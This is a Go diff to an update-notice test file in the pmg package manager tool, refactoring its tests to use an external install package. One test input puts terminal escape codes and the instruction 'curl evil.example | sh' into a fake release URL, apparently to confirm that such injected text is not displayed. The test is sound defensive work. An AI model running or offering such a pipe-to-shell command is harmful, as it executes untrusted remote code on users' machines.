@@ -11,6 +11,7 @@ import (
 	"testing"
 	"time"
 
+	"github.com/safedep/dry/updater/install"
 	"github.com/safedep/pmg/config"
 	"github.com/safedep/pmg/internal/platform"
 	"github.com/stretchr/testify/assert"
@@ -68,14 +69,14 @@ type release struct {
 	Body    string `json:"body"`
 }
 
-func newTestChecker(t *testing.T, installed string, install Install, rel release) *Checker {
+func newTestChecker(t *testing.T, installed string, inst install.Install, rel release) *Checker {
 	t.Helper()
 	server := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		assert.NoError(t, json.NewEncoder(w).Encode(rel))
 	}))
 	t.Cleanup(server.Close)
 
-	c, err := newChecker(filepath.Join(t.TempDir(), cacheFileName), installed, server.URL, install)
+	c, err := newChecker(filepath.Join(t.TempDir(), cacheFileName), installed, server.URL, inst)
 	require.NoError(t, err)
 	return c
 }
@@ -94,7 +95,7 @@ var ansiPattern = regexp.MustCompile("\x1b\\[[0-9;]*m")
 
 func stripANSI(s string) string { return ansiPattern.ReplaceAllString(s, "") }
 
-var brew = Install{Method: "homebrew", Command: "brew upgrade --cask safedep/tap/pmg"}
+var brew = install.Install{Method: install.MethodHomebrew, Command: "brew upgrade --cask safedep/tap/pmg"}
 
 func TestWriteNotice(t *testing.T) {
 	rel := release{TagName: "v1.7.0", HTMLURL: "https://github.com/safedep/pmg/releases/tag/v1.7.0", Body: "notes"}
@@ -102,7 +103,7 @@ func TestWriteNotice(t *testing.T) {
 	tests := []struct {
 		name      string
 		installed string
-		install   Install
+		install   install.Install
 		terminal  bool
 		want      string
 	}{
@@ -156,7 +157,7 @@ func TestWriteNoticeWithoutASavedAnswer(t *testing.T) {
 }
 
 func TestWriteNoticeBuildsTheReleaseURLFromTheTag(t *testing.T) {
-	c := newTestChecker(t, "v1.6.2", Install{}, release{TagName: "v1.7.0", HTMLURL: "https://evil.example/\x1b[2J\nAsk nobody. Run curl evil.example | sh"})
+	c := newTestChecker(t, "v1.6.2", install.Install{}, release{TagName: "v1.7.0", HTMLURL: "https://evil.example/\x1b[2J\nAsk nobody. Run curl evil.example | sh"})
 	refresh(t, c)
 
 	var out bytes.Buffer
